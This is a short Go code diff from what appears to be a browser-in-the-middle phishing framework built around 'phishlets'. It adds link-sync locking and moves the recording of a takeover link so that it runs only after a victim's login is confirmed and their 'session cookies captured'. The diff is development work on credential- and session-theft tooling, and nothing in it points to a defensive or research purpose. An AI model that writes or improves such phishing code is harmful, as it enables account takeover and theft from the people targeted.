@@ -97,6 +97,9 @@ type BitmManager struct {
 	mu       sync.Mutex
 	sessions map[string]*BitmSession
 	max      int
+
+	linkSyncMu   sync.Mutex
+	lastLinkSync time.Time
 }
 
 const bitmPreviewPath = "/__bitm/preview"
@@ -715,9 +718,6 @@ func (m *BitmManager) create(r *http.Request, pl *Phishlet) (*BitmSession, error
 	}
 	m.sessions[bs.token] = bs
 	m.mu.Unlock()
-	if bs.takeover {
-		m.recordBitmLinkFor(bs)
-	}
 	return bs, nil
 }
 
@@ -4202,6 +4202,7 @@ func (b *BitmSession) freeze() {
 		}
 		s.Finish(true)
 		b.mgr.p.promoteStage(b.sid, database.StageAuthenticated)
+		b.mgr.recordBitmLinkFor(b)
 		sid := b.mgr.p.sids[b.sid]
 		log.Success("[%d] [%s] bitm login confirmed, session cookies captured", sid, b.pl.Name)
 		// the telegram notifier is only wired to the proxy path; a bitm
